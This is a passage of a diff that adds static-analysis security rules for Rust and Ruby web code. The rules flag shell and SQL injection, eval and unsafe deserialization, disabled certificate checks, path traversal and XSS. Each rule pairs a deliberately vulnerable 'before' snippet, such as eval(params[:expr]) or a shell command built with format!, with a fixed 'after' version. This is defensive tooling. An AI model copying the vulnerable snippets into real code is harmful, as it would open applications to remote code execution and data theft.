+function rustRule(meta3, checker) {
+  return {
+    ...meta3,
+    // Every rule here counts toward the Web App score
+    category: "webapp",
+    check(file2) {
+      if (!isRust(file2)) return [];
+      const code = maskRust(file2.content);
+      const out = [];
+      checker(file2, code, out);
+      return onePerLine(out, meta3.id);
+    }
+  };
+}
+function statementBefore(code, index) {
+  let start = index;
+  while (start > 0 && index - start < 600 && !";{}".includes(code[start - 1])) start--;
+  return code.substring(start, index);
+}
+function isFixedString(arg) {
+  return /^&?\s*(?:"(?:[^"\\]|\\.)*"|r#*"[^]*?"#*)$/.test(arg.trim());
+}
+var SECRET_WORD = /\b\w*(?:password|passwd|pwd|secret|token|api_?key|otp|nonce|salt|session)\w*\b/i;
+var unsafeRule = rustRule(
+  {
+    id: "webapp-rs-unsafe",
+    name: "Rust: unsafe code",
+    description: "Finds unsafe blocks, functions and impls, and rates them higher when they use raw pointers, transmute, from_raw_parts, get_unchecked or set_len.",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    const risky = /\b(?:transmute(?:_copy)?|from_raw_parts(?:_mut)?|get_unchecked(?:_mut)?|set_len|unwrap_unchecked|from_utf8_unchecked|uninitialized|zeroed|copy_nonoverlapping|offset|add|sub)\s*(?:::\s*<[^>]*>\s*)?\(|\bptr\s*::\s*(?:read|write)\w*\s*\(|\*\s*(?:mut|const)\s+\w|\bas\s+\*(?:mut|const)\b/;
+    for (const match of findAll(code, /\bunsafe\s*\{/g)) {
+      const open2 = (match.index ?? 0) + match[0].length - 1;
+      const body = readCallArgs(code, open2, 4e3);
+      const above = file2.content.substring(Math.max(0, (match.index ?? 0) - 300), match.index ?? 0);
+      const explained = /SAFETY\s*:/i.test(above.split("\n").slice(-4).join("\n"));
+      const severity = risky.test(body) ? explained ? "medium" : "high" : explained ? "low" : "medium";
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-unsafe",
+        severity,
+        file: file2,
+        index: match.index ?? 0,
+        title: risky.test(body) ? "unsafe block uses raw memory tricks" : "unsafe block switches off Rust's safety checks",
+        description: "Inside unsafe, Rust no longer stops out-of-bounds reads, use-after-free and similar bugs. A mistake here can crash the program or let an attacker read or change memory. Keep unsafe code tiny, explain why it is correct in a // SAFETY: comment, and test it with Miri.",
+        fixDescription: "Use the safe version (slice indexing, .get(), Vec methods, bytemuck/zerocopy) or wrap the unsafe part in a small checked function",
+        before: "unsafe { *ptr.add(i) }",
+        after: "slice.get(i).copied()  // returns None instead of reading past the end"
+      }));
+    }
+    for (const match of findAll(code, /\bunsafe\s+(?:extern\s+"[^"]*"\s+)?(?:fn|impl|trait)\b/g)) {
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-unsafe",
+        severity: "low",
+        file: file2,
+        index: match.index ?? 0,
+        title: "An unsafe function, impl or trait is declared",
+        description: "Every caller must uphold rules the compiler can't check. Document them in a # Safety section so callers know what they promise.",
+        fixDescription: "Prefer a safe wrapper; if it must be unsafe, document the rules in a /// # Safety section",
+        before: "pub unsafe fn read_at(p: *const u8) -> u8",
+        after: "pub fn read_at(data: &[u8], i: usize) -> Option<u8>"
+      }));
+    }
+  }
+);
+var unwrapRule = rustRule(
+  {
+    id: "webapp-rs-unwrap-untrusted",
+    name: "Rust: unwrap()/expect() on outside data",
+    description: "Finds unwrap() and expect() right after parsing, decoding or reading outside data (parse, from_str, serde from_*, from_utf8, read_line, env vars, headers, args).",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    const parsing = /\.\s*parse\s*(?:::\s*<[^>]*>)?\s*\(|\bfrom_str\s*\(|\bserde_\w+\s*::\s*from_\w+\s*\(|\b(?:toml|serde_yaml|serde_json|bincode|rmp_serde|ciborium|postcard)\s*::\s*(?:from_\w+|de\w*|decode\w*)\s*\(|\bfrom_utf8\s*\(|\bread_line\s*\(|\bread_to_string\s*\(|\benv\s*::\s*var\s*\(|\bargs\s*\(\s*\)|\.\s*headers\s*\(\s*\)|\bheaders\s*\.\s*get\s*\(|\bdecode\s*\(|\bUrl\s*::\s*parse\s*\(|\btry_into\s*\(|\btry_from\s*\(/;
+    for (const match of findAll(code, /\.\s*(?:unwrap|expect)\s*\(/g)) {
+      const head = statementBefore(code, match.index ?? 0);
+      if (!parsing.test(head)) continue;
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-unwrap-untrusted",
+        severity: "medium",
+        file: file2,
+        index: match.index ?? 0,
+        title: "unwrap() on outside data can crash the program",
+        description: "If the input is wrong (a bad number, broken JSON, a missing header), unwrap() panics. In a server one bad request can take the service down or kill a worker thread, which an attacker can repeat on purpose (denial of service).",
+        fixDescription: "Handle the error with ? or match, and return a clear error to the caller",
+        before: "let n: u32 = input.parse().unwrap();",
+        after: "let n: u32 = input.parse().map_err(|_| Error::BadNumber)?;"
+      }));
+    }
+  }
+);
+var commandRule = rustRule(
+  {
+    id: "webapp-rs-command-injection",
+    name: "Rust: shell commands built from changing text",
+    description: 'Finds Command::new("sh"/"bash"/"cmd"/"powershell") with -c, /C or -Command and a changing argument, and Command::new(format!(...)).',
+    severity: "critical"
+  },
+  (file2, code, out) => {
+    const shell = /\bCommand\s*::\s*new\s*\(\s*"(?:(?:\/usr)?\/bin\/)?(?:sh|bash|zsh|dash|cmd|cmd\.exe|powershell|powershell\.exe|pwsh)"\s*\)/gi;
+    for (const match of findAll(code, shell)) {
+      const nearby = code.substring(match.index ?? 0, (match.index ?? 0) + 900);
+      const nextCommand = nearby.substring(1).search(/\bCommand\s*::\s*new\s*\(/);
+      const chain = nextCommand === -1 ? nearby : nearby.substring(0, nextCommand + 1);
+      const runText = /"(?:-c|\/c|\/C|-Command|-command|-EncodedCommand)"/.test(chain);
+      if (!runText) continue;
+      const argTexts = [...findAll(chain, /\.\s*args?\s*\(/g)].map((m) => readCallArgs(chain, (m.index ?? 0) + m[0].length - 1));
+      const changing = argTexts.some((arg) => arg.split(",").some((part) => part.replace(/^\s*&?\s*\[/, "").replace(/\]\s*$/, "").trim() !== "" && !isFixedString(part.replace(/^\s*&?\s*\[/, "").replace(/\]\s*$/, ""))));
+      if (!changing) continue;
+      const builtWithFormat = (arg) => /\bformat\s*!/.test(arg) || [...arg.matchAll(/&?\s*(\w+)/g)].some((m) => new RegExp(`\\blet\\s+(?:mut\\s+)?${m[1]}\\s*(?::[^=]+)?=\\s*format\\s*!`).test(code.substring(0, match.index ?? 0)));
+      const formatted = argTexts.some(builtWithFormat);
+      out.push(commandFinding(file2, match.index ?? 0, formatted ? "critical" : "high"));
+    }
+    for (const match of findAll(code, /\bCommand\s*::\s*new\s*\(/g)) {
+      const program = readCallArgs(code, (match.index ?? 0) + match[0].length - 1);
+      if (!/\bformat\s*!/.test(program)) continue;
+      out.push(commandFinding(file2, match.index ?? 0, "high"));
+    }
+  }
+);
+function commandFinding(file2, index, severity) {
+  return makeLangFinding({
+    ruleId: "webapp-rs-command-injection",
+    severity,
+    file: file2,
+    index,
+    title: "A shell command is built from changing text",
+    description: "When text runs through sh -c or cmd /C, characters like ; | & and $( ) start new commands. If any part comes from a user, a file name or the network, they can run their own commands on the machine.",
+    fixDescription: 'Call the program directly with Command::new("program").arg(value), one .arg() per value, and no shell',
+    before: 'Command::new("sh").arg("-c").arg(format!("convert {} out.png", name))',
+    after: 'Command::new("convert").arg(name).arg("out.png")'
+  });
+}
+var sqlRule2 = rustRule(
+  {
+    id: "webapp-rs-sql-injection",
+    name: "Rust: SQL built with format!()",
+    description: "Finds query(), execute(), query_as(), prepare(), sql_query() and similar given SQL made with format!() or string joining.",
+    severity: "critical"
+  },
+  (file2, code, out) => {
+    const sinks = /\b(?:query|query_as|query_scalar|query_with|execute|execute_batch|batch_execute|query_row|query_one|query_opt|query_map|prepare|prepare_cached|sql_query|raw_sql)\s*(?:::\s*<[^>]*>\s*)?\(/g;
+    const sqlWords = /\b(?:select|insert|update|delete|drop|create|alter|where|from|into|values|union)\b/i;
+    for (const match of findAll(code, sinks)) {
+      const first = readCallArgs(code, (match.index ?? 0) + match[0].length - 1).split(",")[0] ?? "";
+      const formatted = /\bformat\s*!/.test(first) && sqlWords.test(first);
+      const name = first.replace(/^\s*&\s*/, "").replace(/\.\s*as_str\s*\(\s*\)\s*$/, "").trim();
+      const fromVariable = /^\w+$/.test(name) && new RegExp(`\\blet\\s+(?:mut\\s+)?${name}\\s*(?::[^=]+)?=\\s*(?:format\\s*!\\s*\\(\\s*"[^"]*${sqlWords.source}|"[^"]*${sqlWords.source}[^"]*"\\s*\\.\\s*to_(?:string|owned)\\s*\\(\\s*\\)\\s*\\+)`, "i").test(code.substring(0, match.index ?? 0));
+      const joined = sqlWords.test(first) && /"\s*\+\s*&|\.to_owned\s*\(\s*\)\s*\+/.test(first);
+      if (!formatted && !fromVariable && !joined) continue;
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-sql-injection",
+        severity: "critical",
+        file: file2,
+        index: match.index ?? 0,
+        title: "SQL is built with format!()",
+        description: "Putting values into SQL with format!() lets anyone who controls a value change the query itself, for example reading every user or deleting tables (SQL injection). Rust's type safety doesn't protect SQL text.",
+        fixDescription: "Use placeholders and .bind() (sqlx), params![] (rusqlite) or the query! macro",
+        before: `sqlx::query(&format!("SELECT * FROM users WHERE name = '{}'", name))`,
+        after: 'sqlx::query("SELECT * FROM users WHERE name = $1").bind(name)'
+      }));
+    }
+  }
+);
+var tlsRule2 = rustRule(
+  {
+    id: "webapp-rs-tls-off",
+    name: "Rust: HTTPS certificate checks switched off",
+    description: "Finds danger_accept_invalid_certs(true), danger_accept_invalid_hostnames(true), SslVerifyMode::NONE and rustls verifiers that accept any certificate.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    const patterns = /\bdanger_accept_invalid_(?:certs|hostnames)\s*\(\s*true\s*\)|\bSslVerifyMode\s*::\s*NONE\b|\bset_verify\s*\(\s*(?:openssl\s*::\s*ssl\s*::\s*)?SslVerifyMode\s*::\s*NONE|\.\s*dangerous\s*\(\s*\)\s*\.\s*set_certificate_verifier\s*\(|\b(?:NoCertificateVerification|NoVerifier|AcceptAnyCert\w*|InsecureVerifier|SkipServerVerification)\b/g;
+    for (const match of findAll(code, patterns)) {
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-tls-off",
+        severity: "high",
+        file: file2,
+        index: match.index ?? 0,
+        title: "HTTPS certificate checking is switched off",
+        description: "Without the certificate check your program will talk to anyone pretending to be the real server, so someone on the same network can read passwords and keys in the traffic and change the replies.",
+        fixDescription: "Remove the setting; for a private certificate, add it as a trusted root instead",
+        before: "Client::builder().danger_accept_invalid_certs(true)",
+        after: "Client::builder().add_root_certificate(company_ca)"
+      }));
+    }
+  }
+);
+var weakCryptoRule2 = rustRule(
+  {
+    id: "webapp-rs-weak-crypto",
+    name: "Rust: weak hashing or predictable random numbers for secrets",
+    description: "Finds md5/sha1 on passwords or tokens, and seeded or small random generators (SmallRng, seed_from_u64, fastrand) used to make secrets.",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bmd5\s*::\s*compute\s*\(|\b(?:Md5|Sha1)\s*::\s*(?:new|digest)\s*\(|\bsha1_smol\s*::|\bSha1\s*::\s*from\s*\(/g)) {
+      const line = lineTextAt(code, match.index ?? 0);
+      if (!SECRET_WORD.test(line)) continue;
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-weak-crypto",
+        severity: /pass|pwd/i.test(line) ? "high" : "medium",
+        file: file2,
+        index: match.index ?? 0,
+        title: "md5/sha1 is used for a password or secret",
+        description: "md5 and sha1 are fast and broken, so stolen hashes can be cracked quickly and signatures can be forged.",
+        fixDescription: "Use argon2 or bcrypt for passwords, and HMAC-SHA256 for signatures",
+        before: "md5::compute(password)",
+        after: "argon2::Argon2::default().hash_password(password.as_bytes(), &salt)"
+      }));
+    }
+    for (const match of findAll(code, /\bSmallRng\b|\bseed_from_u64\s*\(|\bfastrand\s*::|\bStdRng\s*::\s*seed_from_u64|\bXorShiftRng\b|\boorandom\s*::/g)) {
+      const line = lineTextAt(code, match.index ?? 0);
+      if (!SECRET_WORD.test(line)) continue;
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-weak-crypto",
+        severity: "medium",
+        file: file2,
+        index: match.index ?? 0,
+        title: "Secret values are made with a predictable random generator",
+        description: "Small or seeded generators are fast but predictable: an attacker who sees a few values can guess the rest, including tokens and reset codes.",
+        fixDescription: "Use rand::rngs::OsRng or rand::thread_rng() for anything secret",
+        before: "let token: u64 = SmallRng::seed_from_u64(now).gen();",
+        after: "let token: u64 = OsRng.gen();"
+      }));
+    }
+  }
+);
+var staticMutRule = rustRule(
+  {
+    id: "webapp-rs-static-mut",
+    name: "Rust: static mut (unprotected shared data)",
+    description: "Finds static mut globals, which any thread can change at the same time.",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bstatic\s+mut\s+\w+/g)) {
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-static-mut",
+        severity: "medium",
+        file: file2,
+        index: match.index ?? 0,
+        title: "static mut can be changed by two threads at once",
+        description: "A static mut has no lock. Two threads touching it at the same time is undefined behaviour, which can corrupt data or crash. The 2024 edition of Rust warns on every use.",
+        fixDescription: "Use an atomic type, a Mutex/RwLock, or OnceLock/LazyLock",
+        before: "static mut COUNTER: u32 = 0;",
+        after: "static COUNTER: AtomicU32 = AtomicU32::new(0);"
+      }));
+    }
+  }
+);
+var pathRule2 = rustRule(
+  {
+    id: "webapp-rs-path-traversal",
+    name: "Rust: file paths built from request data",
+    description: "Finds File::open, fs::read, fs::write, fs::remove_file, NamedFile::open and similar given request, query, form or path values.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    const sinks = /\b(?:File\s*::\s*(?:open|create)|fs\s*::\s*(?:read|read_to_string|write|remove_file|remove_dir_all|copy|rename)|NamedFile\s*::\s*open|ServeFile\s*::\s*new)\s*\(/g;
+    const fromRequest = /\b(?:req|request|query|params|form|payload|path_params|multipart)\s*\.\s*\w+|\bPath\s*\(\s*\w+\s*\)|\.\s*file_name\s*\(\s*\)|\bfilename\b/;
+    for (const match of findAll(code, sinks)) {
+      const args = readCallArgs(code, (match.index ?? 0) + match[0].length - 1);
+      if (!fromRequest.test(args)) continue;
+      out.push(makeLangFinding({
+        ruleId: "webapp-rs-path-traversal",
+        severity: "high",
+        file: file2,
+        index: match.index ?? 0,
+        title: "A file path comes from the request",
+        description: "A visitor can send ../../ in a name to reach files outside the folder you meant, and read secrets or delete files.",
+        fixDescription: "Reject names with .. or slashes, then check the canonical path still starts with your folder",
+        before: 'fs::read(format!("uploads/{}", query.name))',
+        after: 'let p = safe_join("uploads", &query.name)?; fs::read(p)'
+      }));
+    }
+  }
+);
+var rustRules = [
+  unsafeRule,
+  unwrapRule,
+  commandRule,
+  sqlRule2,
+  tlsRule2,
+  weakCryptoRule2,
+  staticMutRule,
+  pathRule2
+];
+
+// src/rules/ruby.ts
+var UNTRUSTED2 = /\bparams\b|\brequest\s*\.|\bcookies\s*\[|\bsession\s*\[|\bgets\b|\bARGV\b|\bSTDIN\b/;
+var SECRET_WORD2 = /\b\w*(?:password|passwd|pwd|secret|token|api_?key|otp|nonce|salt|session|reset|verification)\w*\b/i;
+function isRuby(file2) {
+  return file2.type === "web-ruby";
+}
+function rubyArgs(code, after) {
+  let i = after;
+  while (code[i] === " " || code[i] === "	") i++;
+  if (code[i] === "(") return readCallArgs(code, i);
+  const end = code.indexOf("\n", i);
+  return code.substring(i, end === -1 ? code.length : end);
+}
+function splitArgs2(args) {
+  const parts = [];
+  let depth = 0;
+  let quote = "";
+  let start = 0;
+  for (let i = 0; i < args.length; i++) {
+    const ch = args[i];
+    if (quote) {
+      if (ch === "\\") {
+        i++;
+        continue;
+      }
+      if (ch === quote) quote = "";
+      continue;
+    }
+    if (ch === '"' || ch === "'" || ch === "`") {
+      quote = ch;
+      continue;
+    }
+    if ("([{".includes(ch)) depth++;
+    if (")]}".includes(ch)) depth--;
+    if (ch === "," && depth === 0) {
+      parts.push(args.substring(start, i).trim());
+      start = i + 1;
+    }
+  }
+  parts.push(args.substring(start).trim());
+  return parts.filter((part) => part !== "");
+}
+var heredocCacheCode = null;
+var heredocCache = /* @__PURE__ */ new Map();
+function heredocTable(code) {
+  if (code === heredocCacheCode) return heredocCache;
+  const table = /* @__PURE__ */ new Map();
+  let pos = 0;
+  while (pos < code.length) {
+    const lineEnd = code.indexOf("\n", pos);
+    if (lineEnd === -1) break;
+    const starts = [...code.substring(pos, lineEnd).matchAll(/(?:^|[\s(,=])<<[~-]?(["`]?)([A-Za-z_]\w*)\1/g)].map((m) => m[2]);
+    let next = lineEnd + 1;
+    const bodies = [];
+    for (const word of starts) {
+      const bodyStart = next;
+      while (next < code.length) {
+        const end = code.indexOf("\n", next);
+        const line = code.substring(next, end === -1 ? code.length : end);
+        if (line.trim() === word) {
+          bodies.push({ word, body: code.substring(bodyStart, next) });
+          next = end === -1 ? code.length : end + 1;
+          break;
+        }
+        next = end === -1 ? code.length : end + 1;
+        if (next >= code.length) bodies.push({ word, body: code.substring(bodyStart) });
+      }
+    }
+    if (bodies.length > 0) table.set(lineEnd, bodies);
+    pos = next;
+  }
+  heredocCacheCode = code;
+  heredocCache = table;
+  return table;
+}
+function heredocBody(code, arg, at) {
+  const start = /^<<[~-]?(["`]?)([A-Za-z_]\w*)\1/.exec(arg.trim());
+  if (!start) return "";
+  const lineEnd = code.indexOf("\n", at);
+  return heredocTable(code).get(lineEnd)?.find((h) => h.word === start[2])?.body ?? "";
+}
+function isBuiltString2(arg, code = "", at = 0) {
+  const text = arg.trim().replace(/^\[\s*/, "");
+  if (/^(?:"[^"]*#\{|`[^`]*#\{|%[QWIx]?[([{<|!][^\n]*#\{)/.test(text)) return true;
+  if (/^<<[~-]?["`]?[A-Za-z_]/.test(text) && heredocBody(code, text, at).includes("#{")) return true;
+  if (/["']\s*\+|\+\s*["']/.test(text)) return true;
+  return /["']\s*%\s*[\w([]/.test(text) || /^(?:format|sprintf)\s*\(/.test(text);
+}
+function isPlainLiteral2(arg) {
+  const text = arg.trim();
+  return /^(?:'(?:[^'\\]|\\.)*'|"(?:[^"\\#]|\\.|#(?!\{))*"|:\w+)$/.test(text);
+}
+function rubyRule(meta3, checker) {
+  return {
+    ...meta3,
+    // Every rule here counts toward the Web App score
+    category: "webapp",
+    check(file2) {
+      if (!isRuby(file2)) return [];
+      const code = maskRuby(file2.content);
+      const out = [];
+      checker(file2, code, out);
+      return onePerLine(out, meta3.id);
+    }
+  };
+}
+function add2(out, ruleId, severity, file2, index, title, description, fixDescription, before, after) {
+  out.push(makeLangFinding({ ruleId, severity, file: file2, index, title, description, fixDescription, before, after }));
+}
+var codeExecRule2 = rubyRule(
+  {
+    id: "webapp-rb-code-exec",
+    name: "Ruby: running changing text as code",
+    description: "Finds eval, instance_eval, class_eval and module_eval on changing text, send/public_send with a method name from the request, and constantize on request values.",
+    severity: "critical"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /(?<![\w:])(?:eval|instance_eval|class_eval|module_eval)\b(?![?!])/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      if (/^\s*(?:do\b|\{)/.test(args) || args.trim() === "") continue;
+      const first = splitArgs2(args)[0] ?? "";
+      if (isPlainLiteral2(first)) continue;
+      add2(
+        out,
+        "webapp-rb-code-exec",
+        UNTRUSTED2.test(args) ? "critical" : "high",
+        file2,
+        match.index ?? 0,
+        "eval runs text as Ruby code",
+        "eval and its relatives run whatever text they get as real Ruby code. If any part of that text comes from a user, a file or the network, an attacker can run their own commands on your server.",
+        "Don't run text as code: use a fixed lookup table or a safe parser (JSON.parse) for data",
+        "eval(params[:expr])",
+        "OPERATIONS.fetch(params[:op])  # a fixed list of allowed actions"
+      );
+    }
+    for (const match of findAll(code, /\.\s*(?:send|public_send|__send__|try)\s*\(?\s*(?:params|request\.|cookies\[)/g)) {
+      add2(
+        out,
+        "webapp-rb-code-exec",
+        "critical",
+        file2,
+        match.index ?? 0,
+        "A visitor chooses which method gets called",
+        "send() calls any method by name, including private ones like system or destroy. Taking that name from the request lets a visitor run code or delete data.",
+        "Check the name against a fixed list of allowed methods first",
+        "user.send(params[:field])",
+        "user.public_send(params[:field]) if %w[name email].include?(params[:field])"
+      );
+    }
+    for (const match of findAll(code, /\brender\s*\(?\s*(?:inline|plain_template)\s*:\s*(?:params|request\.|cookies\[|"[^"\n]*#\{)/g)) {
+      add2(
+        out,
+        "webapp-rb-code-exec",
+        "critical",
+        file2,
+        match.index ?? 0,
+        "Visitor text is run as a template",
+        "render inline: treats the text as an ERB template, and <%= %> inside it runs Ruby code. A visitor who controls the text can run commands on the server.",
+        "Render a fixed template and pass the text in as a variable",
+        "render inline: params[:tpl]",
+        "render :preview, locals: { text: params[:tpl] }"
+      );
+    }
+    for (const match of findAll(code, /\b(?:const_get|instance_variable_get|instance_variable_set|class_variable_get|method)\s*\(\s*(?:params|request\.|cookies\[|"[^"\n]*#\{[^}]*(?:params|request))/g)) {
+      add2(
+        out,
+        "webapp-rb-code-exec",
+        "high",
+        file2,
+        match.index ?? 0,
+        "A visitor chooses which class, method or variable is used",
+        "const_get, method() and instance_variable_get with request text let a visitor reach classes, methods or data you never meant to expose.",
+        "Map allowed names to values with a fixed hash",
+        "Object.const_get(params[:k])",
+        '{ "csv" => CsvExport }.fetch(params[:k])'
+      );
+    }
+    for (const match of findAll(code, /\.\s*(?:constantize|safe_constantize)\b/g)) {
+      if (!UNTRUSTED2.test(lineTextAt(code, match.index ?? 0))) continue;
+      add2(
+        out,
+        "webapp-rb-code-exec",
+        "high",
+        file2,
+        match.index ?? 0,
+        "Visitor text is turned into a class name",
+        "constantize on request values lets a visitor pick any class in your app, and some classes run code or touch files when created.",
+        "Map allowed names to classes with a fixed hash",
+        "params[:type].constantize.new",
+        '{ "post" => Post, "page" => Page }.fetch(params[:type]).new'
+      );
+    }
+  }
+);
+var shellRule2 = rubyRule(
+  {
+    id: "webapp-rb-shell-injection",
+    name: "Ruby: shell commands built from changing text",
+    description: "Finds system, exec, spawn, IO.popen and Open3 with one built string, backticks and %x() with #{...}, and Kernel#open on request values (which runs commands for names starting with |).",
+    severity: "critical"
+  },
+  (file2, code, out) => {
+    const description = "A single command string runs through the shell, where characters like ; | & and $( ) start new commands. If part of it comes from a user or a file name, they can run their own commands on the server.";
+    for (const match of findAll(code, /(?<![\w.])(?:Kernel\s*\.\s*)?(?:system|exec|spawn)\b|\bProcess\s*\.\s*spawn\b|\bIO\s*\.\s*popen\b|\bOpen3\s*\.\s*(?:capture2e?|capture3|popen2e?|popen3|pipeline\w*)\b/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      const parts = splitArgs2(args).filter((part) => !/^\{/.test(part));
+      const shellDashC = parts.length >= 3 && /^["'](?:(?:\/usr)?\/bin\/)?(?:sh|bash|zsh|dash)["']$/.test(parts[0]) && /^["']-c["']$/.test(parts[1]) && !isPlainLiteral2(parts[2]);
+      if (parts.length !== 1 && !shellDashC) continue;
+      const command = shellDashC ? parts[2] : parts[0];
+      if (!shellDashC && !isBuiltString2(command, code, match.index ?? 0) && !UNTRUSTED2.test(command)) continue;
+      const severity = UNTRUSTED2.test(command) || UNTRUSTED2.test(heredocBody(code, command, match.index ?? 0)) ? "critical" : "high";
+      add2(
+        out,
+        "webapp-rb-shell-injection",
+        severity,
+        file2,
+        match.index ?? 0,
+        "A shell command is built from changing text",
+        description,
+        'Pass the program and each value as separate arguments: system("convert", name, "out.png")',
+        'system("convert #{name} out.png")',
+        'system("convert", name, "out.png")'
+      );
+    }
+    for (const match of findAll(code, /`[^`\n]*#\{|%x[([{<|!][^\n]*#\{/g)) {
+      const severity = UNTRUSTED2.test(lineTextAt(code, match.index ?? 0)) ? "critical" : "high";
+      add2(
+        out,
+        "webapp-rb-shell-injection",
+        severity,
+        file2,
+        match.index ?? 0,
+        "A shell command is built from changing text",
+        description,
+        "Use Open3.capture2 with separate arguments instead of backticks",
+        "`ping -c 1 #{host}`",
+        'Open3.capture2("ping", "-c", "1", host)'
+      );
+    }
+    for (const match of findAll(code, /(?<![\w.])(?:Kernel\s*\.\s*)?open\s*\(?\s*(?:params|request\.|cookies\[|"\|)/g)) {
+      add2(
+        out,
+        "webapp-rb-shell-injection",
+        "critical",
+        file2,
+        match.index ?? 0,
+        "open() can run a command from a file name",
+        "Kernel#open treats a name starting with | as a command to run. A visitor who controls the name can run anything on the server.",
+        "Use File.open (or File.read) for files and URI(url).open only for checked web addresses",
+        "open(params[:file])",
+        "File.open(safe_path(params[:file]))"
+      );
+    }
+  }
+);
+var sqlRule3 = rubyRule(
+  {
+    id: "webapp-rb-sql-injection",
+    name: "Ruby: SQL built from changing text",
+    description: "Finds ActiveRecord where/order/group/pluck/select/joins/having/from, find_by_sql, update_all, delete_all and connection.execute/exec_query/select_all given SQL built with #{...}, + or %, including heredocs, and order/group/pluck given request values.",
+    severity: "critical"
+  },
+  (file2, code, out) => {
+    const sinks = /(?:\.\s*|(?<![\w.:@$]))(?:where|not|rewhere|find_by_sql|count_by_sql|select|joins|order|reorder|group|having|pluck|from|lock|update_all|delete_all|execute|exec_query|exec_update|exec_delete|select_all|select_one|select_value|select_values|select_rows|query|find_by)\b/g;
+    for (const match of findAll(code, sinks)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      if (/^\s*(?:do\b|\{)/.test(args)) continue;
+      const first = splitArgs2(args)[0] ?? "";
+      const built = isBuiltString2(first, code, match.index ?? 0);
+      const rawParam = /^(?:order|reorder|group|pluck|select|from|lock)/.test(match[0].replace(/^\.\s*/, "")) && /^(?:params|request\.|cookies\[)/.test(first);
+      if (!built && !rawParam) continue;
+      add2(
+        out,
+        "webapp-rb-sql-injection",
+        built ? "critical" : "high",
+        file2,
+        match.index ?? 0,
+        "SQL is built from changing text",
+        "Putting values into SQL with #{...} or + lets anyone who controls a value change the query itself, for example reading every user or deleting tables (SQL injection). ActiveRecord only protects you when values are passed separately.",
+        'Use placeholders (where("name = ?", name)) or a hash (where(name: name)); for order, check the column against a fixed list',
+        `User.where("email = '#{params[:email]}'")`,
+        "User.where(email: params[:email])"
+      );
+    }
+    for (const match of findAll(code, /\bArel\s*\.\s*sql\s*\(\s*(?:params|request\.|cookies\[|"[^"\n]*#\{)/g)) {
+      add2(
+        out,
+        "webapp-rb-sql-injection",
+        "critical",
+        file2,
+        match.index ?? 0,
+        "Visitor text is marked as trusted SQL",
+        "Arel.sql tells Rails the text is safe SQL. Request values inside it can change the query (SQL injection).",
+        "Check the value against a fixed list of columns before using it",
+        "Post.order(Arel.sql(params[:sort]))",
+        "Post.order(SORTS.fetch(params[:sort], :created_at))"
+      );
+    }
+  }
+);
+var deserializeRule2 = rubyRule(
+  {
+    id: "webapp-rb-unsafe-deserialize",
+    name: "Ruby: unsafe loading of saved data",
+    description: "Finds Marshal.load, YAML/Psych.unsafe_load, YAML.load (unsafe before Psych 4 / Ruby 3.1), Oj.load without a safe mode, and JSON.load.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    const fix = "Use JSON.parse, or YAML.safe_load with a short list of permitted classes";
+    for (const match of findAll(code, /\bMarshal\s*\.\s*(?:load|restore)\b|\b(?:YAML|Psych)\s*\.\s*(?:unsafe_load|unsafe_load_file|load_documents)\b/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      add2(
+        out,
+        "webapp-rb-unsafe-deserialize",
+        UNTRUSTED2.test(args) ? "critical" : "high",
+        file2,
+        match.index ?? 0,
+        "Loading this data can run hidden code",
+        "Marshal and unsafe YAML loading can rebuild any Ruby object, and crafted data can use that to run commands (this is how many Rails apps were hacked). Only load data your own app wrote and kept where nobody else can change it.",
+        fix,
+        "Marshal.load(cookies[:cart])",
+        "JSON.parse(cookies[:cart])"
+      );
+    }
+    for (const match of findAll(code, /\b(?:YAML|Psych)\s*\.\s*(?:load|load_file)\b(?!_)|\bOj\s*\.\s*load\b|\bJSON\s*\.\s*load\b/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      if (/^Oj/.test(match[0]) && /mode:\s*:(?:strict|compat|null)/.test(args)) continue;
+      add2(
+        out,
+        "webapp-rb-unsafe-deserialize",
+        "medium",
+        file2,
+        match.index ?? 0,
+        "Data is loaded in a way that can build any object",
+        "On older Ruby (before 3.1) YAML.load can build any object. Oj.load's default mode and JSON.load can also create objects from the data. Crafted input can use this to run code or change data.",
+        fix,
+        "YAML.load(params[:config])",
+        "YAML.safe_load(params[:config], permitted_classes: [Date])"
+      );
+    }
+  }
+);
+var xssRule = rubyRule(
+  {
+    id: "webapp-rb-xss",
+    name: "Ruby: visitor text marked as safe HTML",
+    description: "Finds .html_safe on built strings or request values, and raw() given them.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\.\s*html_safe\b|(?<![\w.])raw\s*\(?/g)) {
+      const line = lineTextAt(code, match.index ?? 0);
+      const subject = match[0].startsWith("raw") ? rubyArgs(code, (match.index ?? 0) + match[0].length) : line.substring(0, line.indexOf(".html_safe") === -1 ? line.length : line.indexOf(".html_safe"));
+      if (!/#\{/.test(subject) && !UNTRUSTED2.test(subject)) continue;
+      const pieces = [...subject.matchAll(/#\{([^}]*)\}/g)].map((m) => m[1].trim());
+      if (pieces.length > 0 && pieces.every((p) => /^(?:h|ERB::Util\.h|ERB::Util\.html_escape|html_escape|sanitize|escape_once|CGI\.escapeHTML)\s*\(/.test(p)) && !UNTRUSTED2.test(subject.replace(/#\{[^}]*\}/g, ""))) continue;
+      add2(
+        out,
+        "webapp-rb-xss",
+        "high",
+        file2,
+        match.index ?? 0,
+        "Visitor text is marked as safe HTML",
